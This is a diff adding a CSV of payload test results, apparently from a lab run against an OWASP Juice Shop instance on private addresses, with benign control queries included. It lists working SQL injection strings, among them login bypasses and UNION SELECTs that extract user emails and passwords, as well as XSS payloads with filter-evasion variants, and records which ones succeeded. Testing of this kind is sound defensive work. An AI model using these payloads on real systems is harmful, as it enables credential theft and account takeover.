@@ -1,0 +1,49 @@
+id,category,target,payload,status,length,items,result,upstream,ms
+S01,sqli,search,',200,30,0,no,192.168.56.31:3000,97
+S02,sqli,search,'))--,200,34158,56,yes,"192.168.56.32:3000, 192.168.56.31:3000",3786
+S03,sqli,search,')) OR 1=1--,200,34158,56,yes,192.168.56.31:3000,2070
+S04,sqli,search,"qwert')) UNION SELECT id,email,password,'4','5','6','7','8','9' FROM Users--",500,1078,,yes,192.168.56.31:3000,131
+S05,sqli,search,"qwert')) UNION SELECT sql,2,3,4,5,6,7,8,9 FROM sqlite_master--",500,1078,,yes,192.168.56.31:3000,56
+S06,sqli,search,')) AND 1=2--,200,30,0,yes,192.168.56.31:3000,2320
+S07,sqli,search,' OR '1'='1,200,26963,46,yes,192.168.56.31:3000,77
+S08,sqli,search,')) OR 1=1/*,200,34158,56,yes,192.168.56.31:3000,43
+S09,sqli,search,')) oR 1=1--,200,34158,56,yes,192.168.56.31:3000,499
+S10,sqli,search,'))/**/OR/**/1=1--,200,34158,56,yes,192.168.56.31:3000,1438
+S11,sqli,search,')) OR 'a'='a'--,200,34158,56,yes,192.168.56.31:3000,31
+S12,sqli,search,')) OR 2>1--,200,34158,56,yes,192.168.56.31:3000,2396
+L01,sqli,login,' OR 1=1--,200,784,,yes,192.168.56.31:3000,448
+L02,sqli,login,admin@juice-sh.op'--,200,784,,yes,192.168.56.31:3000,33
+L03,sqli,login,' OR TRUE--,200,784,,yes,"192.168.56.32:3000, 192.168.56.31:3000",6096
+L04,sqli,login,'/**/OR/**/1=1--,200,784,,yes,192.168.56.31:3000,112
+L05,sqli,login,' oR 1=1--,200,784,,yes,192.168.56.31:3000,41
+L06,sqli,login,' OR 'x'='x'--,200,784,,yes,192.168.56.31:3000,1152
+L07,sqli,login,""" OR """"=""",401,26,,no,192.168.56.31:3000,709
+L08,sqli,login,' OR 2>1--,200,784,,yes,192.168.56.31:3000,38
+X01,xss,search,<script>alert(1)</script>,200,30,0,reached,192.168.56.31:3000,35
+X02,xss,search,<img src=x onerror=alert(1)>,200,30,0,reached,192.168.56.31:3000,38
+X03,xss,search,<svg onload=alert(1)>,200,30,0,reached,192.168.56.31:3000,2084
+X04,xss,search,"<iframe src=""javascript:alert(1)"">",200,30,0,reached,192.168.56.31:3000,89
+X05,xss,search,"""><script>alert(1)</script>",200,30,0,reached,192.168.56.31:3000,19
+X06,xss,search,<body onload=alert(1)>,200,30,0,reached,192.168.56.31:3000,26
+X07,xss,search,"<a href=""javascript:alert(1)"">x</a>",200,30,0,reached,192.168.56.31:3000,1569
+X08,xss,search,<ScRiPt>alert(1)</ScRiPt>,200,30,0,reached,192.168.56.31:3000,98
+X09,xss,search,<img src=x oNeRrOr=alert(1)>,200,30,0,reached,192.168.56.31:3000,26
+X10,xss,search,<svg/onload=alert(1)>,200,30,0,reached,"192.168.56.32:3000, 192.168.56.31:3000",3452
+X11,xss,search,<details open ontoggle=alert(1)>,200,30,0,reached,192.168.56.31:3000,607
+X12,xss,search,javascript:alert(1),200,30,0,reached,192.168.56.31:3000,1155
+X13,xss,search,"<img src=""x"" onerror=""&#97;lert(1)"">",200,30,0,reached,192.168.56.31:3000,22
+X14,xss,search,%3Cscript%3Ealert(1)%3C%2Fscript%3E,200,30,0,reached,192.168.56.31:3000,96
+X15,xss,search,<scr<script>ipt>alert(1)</script>,200,30,0,reached,192.168.56.31:3000,1254
+X16,xss,search,<input autofocus onfocus=alert(1)>,200,30,0,reached,192.168.56.31:3000,1113
+X17,xss,search,<video><source onerror=alert(1)>,200,30,0,reached,192.168.56.31:3000,33
+X18,xss,search,'-alert(1)-',500,956,,reached,192.168.56.31:3000,32
+X19,xss,search,<marquee onstart=alert(1)>,200,30,0,reached,192.168.56.31:3000,628
+X20,xss,search,"<object data=""javascript:alert(1)"">",200,30,0,reached,192.168.56.31:3000,160
+G01,legit,search,apple,200,1617,3,n/a,192.168.56.31:3000,1531
+G02,legit,search,banana juice,200,504,1,n/a,192.168.56.31:3000,20
+G03,legit,search,t-shirt,200,495,1,n/a,192.168.56.31:3000,16
+G04,legit,search,100% organic,200,30,0,n/a,"192.168.56.32:3000, 192.168.56.31:3000",5042
+G05,legit,search,select your favourite juice,200,30,0,n/a,192.168.56.31:3000,96
+G06,legit,search,<3 juice,200,30,0,n/a,192.168.56.31:3000,37
+G07,legit,login,jim@juice-sh.op,401,26,,n/a,192.168.56.31:3000,20
+G08,legit,login,jean-pierre.dupont@example.fr,401,26,,n/a,192.168.56.31:3000,2262
